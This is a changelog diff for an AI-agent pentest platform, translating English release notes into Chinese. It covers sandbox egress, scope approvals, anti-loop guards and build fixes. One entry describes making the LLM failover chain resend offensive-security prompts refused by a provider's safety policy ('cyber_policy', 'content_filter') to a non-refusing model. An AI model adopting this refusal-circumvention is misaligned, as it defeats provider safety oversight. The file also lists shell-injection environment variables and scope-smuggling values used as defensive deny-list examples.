+- **出口保护范围列表可以从批准的任务范围派生** (#421)：`egress-guard/export-scope.sh` 通过新的 `artex -export-egress-guard-scope` 从 PostgreSQL 重新生成 `lists/scope-domains.txt` 和 `lists/scope-cidrs.txt`。它重用了每个任务沙箱出口代理的派生，因此仅导出操作员批准的任务范围、冻结的公司授权和操作员任务允许规则，而不会导出代理添加、自动添加或扩展的行。每个列表都通过重命名进行替换，并且只有在完整导出被读取和检查后才进行；失败或格式错误的导出不会更改这两个列表，并且除非给出 `--allow-empty`，否则会拒绝空导出。覆盖层保持选择加入状态，并且仍然在启动时读取列表，因此防护程序会重新启动以应用它们。
 
-### Changed
+### 改变了
 
-- **Notification severity labels.** Every channel now labels `info` findings `⚪ Info` and drops the label and its separator for a finding without a severity, so a title no longer reads `[] name`. The generic webhook's `SeverityLabel` field changes the same way: a body template or receiver that matched `info` must now match `⚪ Info`. On DingTalk, WeCom and Feishu an unknown severity, which the model sends as free text, is now escaped like the title, so it cannot form a link or bold text.
+- **通知严重性标签。** 每个频道现在都将 `info` 结果标记为 `⚪ Info`，并删除没有严重性的结果的标签及其分隔符，因此标题不再显示 `[] name`。通用 webhook 的 `SeverityLabel` 字段以相同的方式更改：与 `info` 匹配的正文模板或接收器现在必须与 `⚪ Info` 匹配。在钉钉、微信和飞书上，模型以自由文本形式发送的未知严重性现在像标题一样被转义，因此无法形成链接或粗体文本。
 
-- **The LLM failover chain treats a provider content/safety refusal as a reason to try the next profile, not a dead end.** `shouldFailover` returned `false` for every HTTP 400, on the grounds that a malformed request fails identically everywhere. That holds for a malformed or over-long request, but not for a provider content/safety refusal: OpenAI returns 400 `cyber_policy` for offensive-security prompts (and Azure returns 400 `content_filter`), while a different, non-refusing model configured later in the chain may accept the same request — so the chain now fails over on a 400 whose body carries a known refusal code (`cyber_policy`, `content_policy_violation`, `invalid_prompt`, `content_filter`). Matching is on those specific codes, so request-shape 400s that merely contain the word *safety* (OpenAI's `safety_identifier`, Gemini's `safety_settings`) are not retried. Because a refusal is the model's own policy and not an outage, it is excluded from the profile's failover-health score: repeated refusals of one prompt no longer trip a healthy profile's circuit breaker.
+- **LLM 故障转移链将提供程序 content/safety 拒绝视为尝试下一个配置文件的原因，而不是死胡同。** `shouldFailover` 对于每个 HTTP 400 返回 `false`，因为格式错误的请求在所有地方都同样失败。这适用于格式错误或超长的请求，但不适用于提供商 content/safety 拒绝：OpenAI 返回 400 `cyber_policy` 以表示攻击性安全提示（Azure 返回 400 `content_filter`），而链中稍后配置的不同的非拒绝模型可能会接受相同的请求 - 因此链现在在主体带有已知拒绝代码的 400 上进行故障转移（`cyber_policy`、`content_policy_violation`、`invalid_prompt`、`content_filter`）。匹配针对这些特定代码，因此不会重试仅包含单词 *safety* 的请求形状 400（OpenAI 的 `safety_identifier`、Gemini 的 `safety_settings`）。因为拒绝是模型自己的策略而不是中断，所以它被排除在配置文件的故障转移运行状况评分之外：重复拒绝一个提示将不再触发运行状况配置文件的断路器。
 
-- **A wrong current password on `POST /api/auth/change-password` answers 403 instead of 401.** A 401 on that route now means the session is missing or expired, and the client clears the session and returns to the login page. A wrong current password is a failed re-check on a valid session, so it answers 403 with the existing message and the change-password dialog keeps the operator signed in. `/api/auth/login` still answers 401 for bad credentials.
+- ** `POST /api/auth/change-password` 上的错误当前密码会回答 403 而不是 401。** 该路由上的 401 现在意味着会话丢失或过期，客户端会清除会话并返回到登录页面。错误的当前密码意味着对有效会话的重新检查失败，因此它会使用现有消息回答 403，并且更改密码对话框会保持操作员登录状态。`/api/auth/login` 仍会因凭据错误而回答 401。
 
-### Fixed
+### 固定
 
-- **A local build started as root passes the isolation self-test.** Without `ARTEX_JWT_KEY_DIR`, the key directory was the directory of the `artex` binary, which the server chmods to 0700; the Bash shim then could not run that binary as the executor, and `./install.sh` option 2, `./start.sh` and `./artex` stopped at start-up with `the probe did not run through the Bash shim: exit status 126 ... Permission denied`. The default key directory is now `keys/` next to the binary, as in the Docker layout. An install that already has `jwt.key` or `secret.key` next to the binary keeps that location, so its stored secrets stay readable; Docker, the GHCR stack and any explicit `ARTEX_JWT_KEY_DIR` are unchanged.
+- **以 root 身份启动的本地构建通过了隔离自检。** 如果没有 `ARTEX_JWT_KEY_DIR`，关键目录是 `artex` 二进制文件的目录，服务器将其 chmod 为 0700；然后，Bash shim 无法作为执行程序运行该二进制文件，并且 `./install.sh` 选项 2、`./start.sh` 和 `./artex` 在使用 `the probe did not run through the Bash shim: exit status 126 ... Permission denied` 启动时停止。默认密钥目录现在是二进制文件旁边的 `keys/`，如 Docker 布局中所示。二进制文件旁边已经有 `jwt.key` 或 `secret.key` 的安装会保留该位置，因此其存储的机密保持可读； Docker、GHCR 堆栈和任何显式 `ARTEX_JWT_KEY_DIR` 均保持不变。
 
-- **The session composer stays on screen when the task header grows.** The sessions tab reserved a fixed height for the task page header, so the scope approval banner, which shows one chip per pending entry and can hold hundreds on a busy task, pushed the message box below the viewport. The tab now sizes its panes from the header's measured height, and the banner folds a list of more than 6 entries behind an Expand/Collapse toggle, with Approve all still on its first row.
+- **当任务标题增大时，会话编辑器会保留在屏幕上。** 会话选项卡为任务页面标题保留了固定的高度，因此范围批准横幅（每个待处理条目显示一个筹码，并且可以在繁忙的任务中容纳数百个筹码）将消息框推到了视口下方。现在，该选项卡根据标题的测量高度调整其窗格大小，并且横幅将超过 6 个条目的列表折叠在 Expand/Collapse 切换后面，“全部批准”仍位于其第一行。
 
-- **Quiet notification channels keep their rate-limit burst.** The notifier took tokens on every 3-second tick before checking whether anything was ready to send and never returned unused tokens, so idle ticks (or local render failures that made no HTTP request) drained a low-rate channel's bucket and delayed the first finding after a quiet period by up to `60/rate` seconds. Unused tokens are now returned to the bucket at the end of each channel round.
+- **安静的通知通道保持其速率限制突发。**通知程序在检查是否有任何内容准备发送之前每 3 秒一次获取一次令牌，并且从未返回未使用的令牌，因此空闲的滴答（或未发出 HTTP 请求的本地渲染失败）耗尽了低速率通道的存储桶，并将安静期后的第一个发现延迟了最多 `60/rate` 秒。现在，未使用的令牌会在每个通道轮结束时返回到存储桶中。
 
-- **A container removal that another cleanup already started no longer pauses the task as a runner outage.** While a pause or a delete removed a task's container, a concurrent exec cleanup could get Docker's 409 `removal of container ... is already in progress`; the runner reported it as an error, answered HTTP 500, and the panel classified the runner as unavailable and paused a healthy task. The runner now treats that conflict, and `container is marked for removal`, as an in-flight removal: it waits (up to 5s, bounded by the cleanup context) until the container is gone and only then reports success, so a removal that never completes is still a retryable error. Other 409 conflicts stay errors.
+- **另一个清理已开始的容器删除不再将任务作为运行程序中断而暂停。**虽然暂停或删除删除了任务的容器，但并发执行清理可能会获取 Docker 的 409 `removal of container ... is already in progress`；运行程序将其报告为错误，回答 HTTP 500，面板将运行程序分类为不可用并暂停正常任务。运行程序现在将该冲突和 `container is marked for removal` 视为进行中删除：它会等待（最多 5 秒，受清理上下文限制）直到容器消失，然后才报告成功，因此从未完成的删除仍然是可重试的错误。其他 409 冲突仍然是错误。
 
-- **`list_llm_profiles` reports the global engine LLM configuration (#1344).** Alongside the saved profile list, the tool now reports whether the global engine LLM is configured and its non-secret format and model, so an empty profile list is no longer mistaken for no LLM configuration. Existing installs receive the new tool description once unless an operator edited it.
+- **`list_llm_profiles` 报告全局引擎 LLM 配置 (#1344)。** 除了保存的配置文件列表之外，该工具现在还报告全局引擎 LLM 是否已配置及其非秘密格式和模型，因此空配置文件列表不再被误认为没有 LLM 配置。现有安装会收到新工具描述一次，除非操作员对其进行了编辑。
 
-- **A sandboxed command that names the task's own egress proxy no longer asks for an approval that cannot succeed (#1140).** In `ARTEX_SANDBOX=required`, `curl -x http://artex-egress-<task>:3128 ...` or `ALL_PROXY=socks5h://artex-egress-<task>:1080 ...` in Bash (once a block or task allow rule turned the target scan on) or in the interactive shell opened an approval request for the proxy, whose name resolves only on the task network. The proxy's HTTP and SOCKS ports are now exempt for commands the task's worker runs (Bash, `shell_open`, `shell_send`, and custom command and script tools): the pass is logged and block rules still apply first. Connections the panel opens itself, other tools' checks, another port, another task's proxy and unsandboxed calls are gated as before, and so is a proxy named without its port.
-- **A sandboxed task's own egress proxy is never written to the task scope (#1140).** In `ARTEX_SANDBOX=required` the agent could record the proxy's name or its task-network address (`172.29.0.2/32`) through `add_task_scope`, `network_access` or the auto scope of `insert_assets` and intent targets. The runner now reports the proxy's address in the exec response (`proxy_hosts`), and those writers skip the proxy: `add_task_scope` returns an error for that entry, `network_access` answers `platform_proxy`, and for a service or endpoint only the proxy field is dropped, so a real host reached at the proxy's address still lands in scope.
-- **Standalone chats in sandbox required mode no longer offer tools that cannot run (#805).** With `ARTEX_SANDBOX=required`, a standalone conversation has no task sandbox, so Bash, custom command and script tools always failed and WebFetch and custom HTTP tools were refused by an egress policy that allows nothing; the model kept retrying them. Those tools are now withheld from such runs, and the agent's prompt says why and to run the work as a task. Retest conversations and task runs keep them, and nothing falls back to host execution.
-- **Sandboxed Bash can read the built-in skill files (#977).** With `ARTEX_SANDBOX=required`, Bash runs in the per-task worker, which had no `/app/skills`, so the skill files the Skill tool points to through its base directory and `${SKILL_DIR}` (a skill's `scripts/` and `references/`) did not exist there. The worker image now bakes the repository's `skills/` read-only at `/app/skills`, the panel image's default skill dir, so those files are present in the worker. This covers built-in skills only: skills created or edited at runtime through the panel, and a non-default skill dir (`ARTEX_SKILL_DIR`, native installs), are not visible to sandboxed Bash. Rebuild the worker image to get it.
-- **The runner, egress-proxy and mcp-rea images build again.** `sandbox/` imports `internal/managementnet` since the management-network protection (#1210), but `Dockerfile.runner`, `Dockerfile.egress-proxy` and `Dockerfile.mcp-rea` copied only `sandbox/` and their command into the build stage, so `docker compose build artex-runner`, `--profile build-only build artex-egress-proxy` and `docker build -f Dockerfile.mcp-rea` failed with `no required module provides package github.com/Autumn-27/artex/internal/managementnet` and a fresh install could not start. All three Dockerfiles now copy that package, and a test checks that every module package these images build is copied into their build stage.
+- **命名任务自己的出口代理的沙箱命令不再要求无法成功的批准 (#1140)。** 在 Bash 中的 `ARTEX_SANDBOX=required`、`curl -x http://artex-egress-<task>:3128 ...` 或 `ALL_PROXY=socks5h://artex-egress-<task>:1080 ...` 中（一旦块或任务允许规则打开目标扫描）或在交互式 shell 中打开代理的批准请求，其名称仅在任务网络上解析。代理的 HTTP 和 SOCKS 端口现在不受任务工作线程运行的命令（Bash、`shell_open`、`shell_send` 以及自定义命令和脚本工具）的影响：传递会被记录，并且阻止规则仍然首先适用。面板自行打开的连接、其他工具的检查、另一个端口、另一个任务的代理和未沙箱的调用都像以前一样被门控，并且没有其端口命名的代理也是如此。
+- **沙箱任务自己的出口代理永远不会写入任务范围 (#1140)。** 在 `ARTEX_SANDBOX=required` 中，代理可以通过 `add_task_scope`、`network_access` 或 `insert_assets` 和意图目标的自动范围记录代理的名称或其任务网络地址 (`172.29.0.2/32`)。运行程序现在在执行响应 (`proxy_hosts`) 中报告代理的地址，并且这些编写器会跳过代理：`add_task_scope` 返回该条目的错误，`network_access` 回答 `platform_proxy`，并且对于服务或端点，仅删除代理字段，因此在代理地址处到达的真实主机仍然落在范围内。
+- **在需要沙箱模式下的独立聊天不再提供无法运行的工具 (#805)。** 使用 `ARTEX_SANDBOX=required`，独立对话没有任务沙箱，因此 Bash、自定义命令和脚本工具总是失败，并且 WebFetch 和自定义 HTTP 工具被不允许任何内容的出口策略拒绝；模型不断地重试它们。这些工具现在被禁止进行此类运行，代理的提示会说明原因并将工作作为任务来运行。重新测试对话和任务运行会保留它们，并且不会回退到主机执行。
+- **沙箱 Bash 可以读取内置技能文件 (#977)。** 使用 `ARTEX_SANDBOX=required`，Bash 在每任务工作线程中运行，该工作线程没有 `/app/skills`，因此技能工具通过其基本目录指向的技能文件和 `${SKILL_DIR}`（技能的 `scripts/` 和 `references/`）在那里不存在。现在，工作人员映像将存储库的 `skills/` 烘焙为只读，位于 `/app/skills`（面板映像的默认技能目录），因此这些文件存在于工作人员中。这仅涵盖内置技能：通过面板在运行时创建或编辑的技能以及非默认技能目录（`ARTEX_SKILL_DIR`，本机安装）对沙箱 Bash 不可见。重建worker镜像来获取它。
+- **运行程序、egress-proxy 和 mcp-rea 映像再次构建。** `sandbox/` 自管理网络保护 (#1210) 以来导入 `internal/managementnet`，但 `Dockerfile.runner`、`Dockerfile.egress-proxy` 和 `Dockerfile.mcp-rea` 仅将 `sandbox/` 及其命令复制到构建阶段，因此 `docker compose build artex-runner`、`--profile build-only build artex-egress-proxy` 和 `docker build -f Dockerfile.mcp-rea` `no required module provides package github.com/Autumn-27/artex/internal/managementnet` 失败，全新安装无法启动。现在，所有三个 Dockerfile 都会复制该包，并进行测试检查这些映像构建的每个模块包是否都已复制到其构建阶段。
 
-- **The scope approval banner omits IP and CIDR rows already covered by an approved network (#1283).** An approved, unexpanded IP/CIDR grant on the task now hides pending IP/CIDR rows wholly contained by that network, matching the target gate and sandbox egress containment rules. Exact approved keys still clear inherited copies for every scope kind. Domain rows remain exact-match because broader domain grants do not select subdomain assets in the task asset read paths, and a network overlapping the Kubernetes backend's default-denied prefixes fails closed and covers no other banner row.
-- **The scope approval banner recognizes the task's approved company egress.** Agent-written IP rows inside a CIDR frozen from an approved company grant (`task_scope_egress`) no longer appear as pending: `GET /api/tasks/{id}/scope` now returns the same grants the target gate honors (`db.TaskEgressGrants`), and the banner accepts a CIDR grant only when both sandbox backends can enforce it. IPs outside every approved task and company grant stay pending, and stored approval rows are not rewritten.
-- **Sandboxed worker commands are recorded while traffic capture is on.** In `ARTEX_SANDBOX=required` mode a worker's `curl`, `python` or `nuclei` went through the task egress proxy, which relayed to targets directly and never reached the recording proxy, so nothing a worker sent landed in Traffic; the panel also passed its own CA path in `SSL_CERT_FILE` and the other CA variables, a path that does not exist in the worker. With capture on and `ARTEX_CAPTURE_UPSTREAM` set on the runner (the compose files set `artex:8788` and attach the panel to a new internal `capture-net`, which a task's proxy joins only while it is chained and whose subnet is on every proxy's never-list; the panel does not join `egress-net`), the egress proxy first checks each request against the task scope and never-list and logs it as before, then hands an allowed one to the recording proxy with an `artex-capture` marker. The marker carries a capture token the recording proxy makes at startup and the runner gives to the task's proxy: the chain opens only for that token, on the first request of a connection, and a marker without it is refused. For a marked connection the recording proxy dials no target itself: every upstream connection goes back through the same egress proxy's direct leg (`:3129`), which checks, pins and dials it under the same policy and logs `capture-` entries, so a redirect or a rebinding name is still refused. The runner mounts the recording CA (validated as CA certificates only) read-only at `/etc/artex-capture` and points the CA variables there. With capture off, or `ARTEX_CAPTURE_UPSTREAM` empty, nothing changes. SOCKS5 traffic, including the `nmap` wrapper, is not recorded; the Kubernetes backend is unchanged.
-- **WebFetch and http tools reach the recording proxy in sandbox required mode.** With traffic capture on and `ARTEX_SANDBOX=required`, WebFetch and an http tool with `use_recording_proxy` go through the recording proxy on `127.0.0.1:8788`, but the sandbox dialer checked that proxy as if it were the target, so every call failed with `egress denied: IP 127.0.0.1 is not in task scope CIDRs` unless loopback was put in the task scope. The panel now registers the recording proxy's address at startup, and the sandbox dialer opens that exact `host:port` as a proxy hop when it is the proxy of the call. It pins each such connection, so the recording proxy sends the upstream connection to a loopback leg of the panel where the task egress policy resolves, checks and dials the target (through the global egress proxy when one is set): a name that rebinds to loopback or a metadata address after the URL check is refused. Nothing else changes: the target URL and every redirect hop are still checked against the task egress policy before the proxy is asked for them, another loopback address or port, the proxy's name instead of its address, a tool's own proxy and a global proxy are still checked as targets, and a redirect to the recording proxy itself is refused. The shared browser is not affected: Chromium dials its proxy itself and the panel checks each navigation URL.
-- **Approving an agent-requested host clears the unapproved-scope banner with one grant (#1139, #1203).** An `ip` scope row stores its address as a host network (`a.b.c.d/32`, `v6/128`), and the banner sent that value back; `POST /api/tasks/{id}/scope` files any value with a mask as `kind=cidr`, so the approval created an approved `cidr` twin and left the `ip` row pending. A host prefix (IPv4 `/32` or IPv6 `/128` only) is now approved as a bare `ip` whichever kind stored it, so an own-task agent's `ip` row is promoted (an inherited row instead gets a grant on the viewing task), an `ip` and `cidr` row for the same host collapse to one pending entry, and **Approve all** creates one grant per host instead of two. Both the banner and the Overview form re-read the task scope before writing: the Overview add uses the same canonical form and reuses an equivalent approved, unexpanded own-task host row (including a `cidr` `/32` twin), and the banner skips a host another writer already approved (aborting the approval if that read fails, rather than writing from the stale snapshot, and reporting when nothing selected is still pending), so an approval updates one grant instead of creating a second one; a pending or expanded row is not reused from a stale snapshot; equivalent prefix spellings such as `/032` and `/0128`, and equivalent IPv6 address spellings such as `2001:0db8::1` and `2001:db8::1`, are treated as the same host. An IPv4-mapped IPv6 host (`::ffff:0:0/96`) keeps its `cidr` `/128` spelling because the server rebuilds a bare address as an invalid `/32`, which PostgreSQL rejects. An approval already stored as a `cidr` twin hides the pending `ip` row from the banner on a cold load without clearing it from storage, so it can reappear if the approved twin is deleted. Stored rows are not migrated; a wider net, an IPv6 `/32` network, another host, or a grant on another task stays pending, and a malformed host prefix is left unchanged for the server to reject.
-- The planner now sees, each round, the hosts the sandbox egress proxy refused, marked approved now, no DNS address or not approved, so a host refused before its scope was approved is retried instead of being reported unreachable; the planner and the network_access tool also state that SERVFAIL from DNS tools in the sandbox is not a missing record. A refused destination that is not a host name (a worker chooses what it asks the proxy for) is not shown, and a host is marked approved now when the scope the task's proxy is given covers it (approved scope rows and enabled allow rules), never for an address on the proxy's never-list.
-- The sandbox egress proxy no longer reports an in-scope host that does not resolve as a scope refusal: it answers 502 (SOCKS host unreachable) with TARGET_RESOLVE_FAILED and logs the new decision resolve_failed, and an unreachable upstream is a 502 instead of a 403.
-- **Approving a target name that does not exist closes the request instead of holding the call (#1196).** A target requested by name is resolved when it is approved; when the resolver answered that the name does not exist (for A and AAAA, each asked on its own, so a SERVFAIL next to an empty answer is not taken for a missing name), such as a container-only name the panel cannot see, the approval was refused with 422 and the request stayed pending, so the waiting call stayed blocked until someone denied it, and no approval could ever complete it. The request is now closed as denied by the system with the lookup error as the reason (the API answers 409), nothing is pinned, and the transcript's approval card reloads to show the decision. In a Turbo task the call ends with `TARGET_RESOLVE_FAILED`, also when Turbo is switched on while it waits. A later call to the name asks again. Any other lookup failure, such as a timeout, still refuses the approval with 422 and leaves the request open to approve again.
-- **Nmap TCP connect scans in a sandboxed task reach approved targets through the task proxy (#1060).** The worker has no default route and stock nmap ignores `ALL_PROXY`, so `nmap -sT` reported an open port of an approved target as `filtered (net-unreach)`. The worker image now puts a TCP connect scan on the PATH as `nmap` (`cmd/artex-nmap`) that makes each connection through the task's SOCKS5 proxy, so the proxy's scope, never-list and audit log still decide every connection. A port is reported `open` only when the proxy made the connection; any other port, and a scan with no usable proxy, is reported inconclusive, never closed or filtered. Raw SYN, UDP and ICMP modes are refused, `-sV` and `-sC` are not supported, and a run is capped at 1024 connections and 5 minutes. Rebuild the worker image to get it.
-- **Repeated identical MCP and ExecuteExtraTool reads trip the poll loop.** The poll-loop guard only signed Bash and WebFetch, and every other tool — including `ExecuteExtraTool`, which is how every MCP and deferred tool runs — reset the streak. A worker could navigate to the same URL, evaluate the same expression, or snapshot the same page, with a `sleep` between the calls, for the whole intent. Those calls are now signed like a read: the inner tool name plus a canonical JSON fingerprint of its parameters, so key order and the wrapper envelope do not hide a repeat. A direct `mcp__…` call is signed the same way. By default, the response must match too, even for browser reads. Automatic classification ignores the MCP server name. `ARTEX_ANTIPOLL_READ_TOOLS`, `ARTEX_ANTIPOLL_WAIT_TOOLS` and `ARTEX_ANTIPOLL_MUTATE_TOOLS` override that classification by full tool name. A write (click, type, fill, submit, or HTTP POST/PUT/PATCH/DELETE) breaks the streak, and platform tools such as `SearchExtraTools` and `record_fact` still reset it. The same canonical identity is what the failure loop counts, so three identical MCP errors pause the intent under the inner tool name. `ARTEX_ANTIPOLL_REPEAT` and `ARTEX_FAILLOOP_REPEAT` override the threshold of 3 (2–100; unset or invalid keeps 3). `ARTEX_ANTIPOLL_EXTRA_RESPONSE_HASH=0` explicitly disables response matching for extra tools. `ARTEX_ANTIPOLL_EXTRA_TOOLS` adds exact names or `prefix*` entries for tools that are neither `ExecuteExtraTool` nor `mcp__…`. Bash and WebFetch signatures are unchanged.
-- **Docker downloads retry transient failures.** The Dockerfile's checksum-verified downloads of the recon tool releases and Node now retry up to five times on any error, so a brief network or DNS hiccup no longer fails the whole image build. Checksum verification is unchanged.
-- **Agents are shown the container work directory in sandbox mode.** In `ARTEX_SANDBOX=required` mode the prompt named the panel host path under `/app/data/tasks`, so a script that used an absolute path wrote to the read-only `/app` and lost its captured responses. The prompt now names the worker path (`/workspace/...`) and tells the agent to use relative paths for shell and file tools.
-- **Finding retests get an independent sandbox in required mode** (related to #805): the first retest turn uses its own worker and workspace, shared by Bash and file tools, and inherits only the source task's operator-approved egress scope. Completion, failure and cancellation remove the worker, proxy and network while retaining evidence files. Shutdown waits for conversation cleanup. Standalone chats and follow-up discussion of sealed retests still have no execution context.
-- **An IPv6 scope of a Kubernetes task no longer reaches denied IPv4 ranges through NAT64.** A NAT64 gateway connects `64:ff9b::a.b.c.d` to `a.b.c.d`, so a scope covering `64:ff9b::/96` could reach loopback, the private ranges and the cluster's own ranges; the never-reachable list held only the NAT64 form of link-local. It now holds the NAT64 form of each IPv4 range the proxy pod cannot reach without a scope (the private, loopback, link-local, metadata, multicast and reserved ranges, `ARTEX_KUBE_PROXY_DENIED_CIDRS`, the cluster CIDRs and the API server), derived from that list: `64:ff9b::7f00:0/104` for `127.0.0.0/8`. The NetworkPolicy excepts them from each IPv6 scope block that contains them and drops a block inside one, and the proxy refuses them.
-- **A Kubernetes task with an IPv6 scope containing `::ffff:0:0/96`, such as `::/0`, `::/1` or `::/8`, can run.** The proxy NetworkPolicy listed the IPv4-mapped range `::ffff:0:0/96` as an except of that block, and the API server rejects it, so every exec of the task failed. The mapped range is no longer added; mapped addresses leave the pod as IPv4, where the IPv4 rules apply, and the proxy checks them as IPv4.
-- **The goal decomposer caches its system prompt**: `DecomposeGoalsWithProvider` built its session without a `DynamicBoundary`, and Norma reads 0 as "no cache breakpoint", so each turn of goal decomposition resent its tools and system prompt uncached on Anthropic profiles. It now sets 1, the same breakpoint #836 gave the other agents without global MCP tools.
-- **Exec requests can no longer set the worker's proxy, `PATH` or interpreter start-up variables, or smuggle scope entries.** The runner accepted any non-secret env name in an exec request. It now refuses with 400 the proxy variables (any case), `PATH`, `LD_*`, and variables that make a shell or interpreter run extra code (`BASH_ENV`, `ENV`, `SHELLOPTS`, `PS4`, `NODE_OPTIONS`, `PERL5OPT`, `PYTHONSTARTUP` and similar); the panel drops them from the env it forwards. Scope entries are checked one by one and passed on in canonical form: an entry that is not a valid domain, prefix or address, or an IPv6 address with a zone, is dropped and logged with the task, never split at a comma, so `1.2.3.4/32,10.0.0.0/8` or `fe80::1%x,0.0.0.0/0` can no longer add scope nobody approved. Scope lists are capped at 8,192 entries and 120 KiB each.
-- **Docker updates reuse the runtime image layers again**: the runtime stage declared `ARTEX_VERSION` and `ARTEX_REVISION` before its first `RUN`, and a declared build argument is part of the cache key of every later `RUN`. `update.sh` writes the new commit into `.env`, so each update reinstalled apt packages, bbot, Playwright and the rest of the stage (6 to 11 minutes per update) and left another copy of about 8 GB of layers in the build cache. The arguments and the `LABEL` that uses them now come at the end of the stage. The Go, Next.js and npm caches are also kept between builds as BuildKit cache mounts, so a code change recompiles only what changed: an update rebuild drops to well under a minute.
-- **A command that exits 124 no longer removes the Docker worker.** The runner treated every exit code 124 as its own timeout and removed the task's worker container, which also stopped the task's background jobs. Commands such as `timeout 5 curl ...` exit 124 by themselves. An exit 124 now counts as a runner timeout only when the command ran for at least `timeout_ms`.
-- **An `exact_ip` task allow rule grants sandbox egress**: the egress allowlist read task allow rules of kind `ip`, which the rule tables never store, so an `exact_ip` allow rule granted nothing. A task scoped to one private address (`10.0.0.5`) could not reach it from the sandbox, directly or through a name resolving only to it. `exact_ip` allow rules now join the allowed CIDRs as a host prefix, like `cidr` allow rules.
-- **Malformed domain patterns are refused on asset interception rules.** `exact_domain` and `domain_suffix` patterns (global rules, task rules, task creation and task templates) are now answered 400 when they contain whitespace or a control character, an empty label (`a..example.com`, a leading dot, or more than one trailing dot: `example.com..` used to be stored as `example.com.`, a form raw consumers do not match), a single label (`com`, refused for `domain_suffix` too, so a TLD-wide rule is out of scope), a URL or wildcard character (`*`, `/`, `:`; `exact_domain` took `https://example.com` or `*.example.com` and never matched), an IP literal or an all-digit last label (`192.0.2.1`, `127.1`; use `exact_ip` or `cidr`), or a non-ASCII or `xn--` label the IDNA profile refuses (`_bücher.example`), which has no single canonical spelling. `fuzzy_domain` patterns refuse whitespace, control characters and a doubled dot (including the ideographic and fullwidth dots after canonicalisation), and keep leading and trailing dots and single labels (`.gov.cn`). Valid domains are stored exactly as before, and the matcher still canonicalizes targets leniently. Existing rows are not migrated. The intercept layer now uses `idna.Lookup` for target names, the profile the rules use; the previous profile had the same options, so target normalisation does not change, and its comment wrongly said it accepted underscore labels: both profiles refuse them, and such a name is compared lower-cased as written.
-- **Switching a task's target gate off releases its waiting approvals**: the waiter observes the live flag on its 2 s poll, closes open requests so a late click can no longer pin the target, and lets a plain target-gated call continue as it would on an ungated task; a call whose rule or judge approval was merged into the request is told to retry, since that approval was not given. An approval clicked after the switch (before the close, or on another instance) is refused under the task row lock and recorded as a system denial without approver; the decide API answers 409 (#804).
-- **`GET /api/tasks/{id}/scope` reports scope approval**: the query behind it did not select `approved_by_operator` or `expanded`, so every row came back with `approved_by_operator: false` and `expanded: false`, including operator-approved rows that grant sandbox egress. The rows now carry both columns as stored, for the task's own scope and for its source tasks' scope.
-- **The OpenAI Responses format no longer defaults to `gpt-5`**: OpenAI shuts `gpt-5` down on 2026-12-11 and lists `gpt-6.2-sol` as its replacement, so `ARTEX_LLM_PROVIDER=openai-responses` without `ARTEX_LLM_MODEL` (or a profile saved through the API without a model) would start failing then. The default is now `gpt-6.2-sol`; a model set in the profile or in `ARTEX_LLM_MODEL` is kept as is. A gateway set with `ARTEX_LLM_BASE_URL` that does not serve `gpt-6.2-sol` needs `ARTEX_LLM_MODEL` set explicitly.
-- **`start.sh` stops during a crash backoff**: a SIGTERM or SIGINT that arrived while the supervisor slept before a restart was handled only after the sleep, and the loop then started `artex` again and waited on it, so `docker stop` waited out its grace period and SIGKILLed a freshly started server. The backoff sleep can now be interrupted, and the loop checks for a pending stop before each launch. `scripts/test-start-sh.sh` covers it in CI.
-- **A paused task no longer times out**: the deadline coordinator kept counting while a task was paused, so a task paused past its deadline (or restored paused after a restart) ran a final planner round and was set to `timeout` before it could be resumed, and after a resume the engine still used the deadline cached before the pause. The coordinator now waits while the task is paused, and resuming refreshes the cached deadline with the paused interval credited back (#1).
-- **The empty sandbox egress warning is written once per task start.** In `ARTEX_SANDBOX=required` mode, the warning added in #833 for a task whose scope rows grant no egress was appended again, as an activity and a log line, on every `Engine.Run` call. The engine calls `Run` again on a task that is already running (resume, intent rerun, finding follow-up, goal decomposition, the active-task endpoint), so the activity feed filled up with copies. The check now runs only when the task really starts.
-- **Chat bot commands accept their arguments after a line break or a tab.** `parseCommand` split the command from its arguments only at a space, so `/task` followed by a newline and `42` got "Unknown command", and `/task@bot` followed by a newline and `42` was taken as addressed to another bot and ignored. It now splits at the first whitespace character.
-- **File sizes just under 1 MB or 1 GB no longer show as "1024.0 KB" or "1024.0 MB".** `formatBytes` moved to the next unit only from 1024, and the one-decimal value rounds up to "1024.0" from 1023.95, so 1,048,575 bytes showed as "1024.0 KB". It now moves to the next unit from 1023.95, as `formatTokens` does for "1000k".
-- **Retargeting a task rewrites only the old host, not longer hosts that contain it.** `RetargetTask` replaced every case-insensitive occurrence of the old host in the goal, open goal nodes and constraints, so retargeting `10.0.0.1` also turned `10.0.0.10` into `10.0.0.50`, and `example.com` rewrote `notexample.com` and `example.com.evil.net`. A match is now replaced only when it is not part of a longer host name or address; subdomains such as `api.example.com` still follow the new host. The `[Target: ...]` suffix is also decided on whole hosts, so a goal naming `10.0.0.10` gets it when the new target is `10.0.0.1`.
-- **The checkout-build instructions now build the per-task sandbox images.** `artex-worker` and `artex-egress-proxy` are build-only services in `docker-compose.yml` — the runner instantiates one container of each per task from the Docker socket — and a plain `docker compose up -d --build` selects neither, so an install that followed the README quick start, the README and INSTALL.md Option 2, the Docker Desktop note, `docs/OPS.md` or the manual update instructions started a healthy-looking stack whose first task failed with `No such image: artex-egress-proxy:local` and paused as sandbox-unavailable (#900; also the fresh-install repro behind #981). `install.sh` and `update.sh` already built the three images; every documented manual path now shows the same two build commands (`docker compose build artex artex-runner`, then `docker compose --profile build-only build artex-worker artex-egress-proxy`) before `docker compose up -d`, the README's description of `./update.sh` matches what the script runs, and `docs/install-video-script.md` records the corrected commands.
-- **A worker repeating one deterministically failing tool call pauses the intent for operator input (#894).** The poll-loop and constant-response guards only fired on successful results, so a worker that kept calling the same tool with the same input and getting the same error — for example a coverage tool answering `record_coverage requires a task context` on a targetless intent — could retry it every turn until the run hit its turn cap, burning tokens without progress. A failure-loop guard now watches worker runs in the shared capture path: it counts error results per (tool, input, error) signature, normalises the input JSON so formatting differences are the same call, and strips the per-call `UNTRUSTED_OUTPUT` nonce before comparing outputs; the budget wrap-up refusal that replaces a refused tool call once the intent's budget is used up does not count, so an exhausted intent settles normally instead of pausing on its own refusals. After the third identical failure the run is cancelled with `ErrFailLoopDetected`, the engine settles the intent as paused and posts an `OPERATOR INPUT REQUESTED` activity naming the tool, so the operator can reply with guidance and the intent resumes from its transcript. A later success on the same call clears its failure count, so an intermittent failure does not accumulate into a pause.
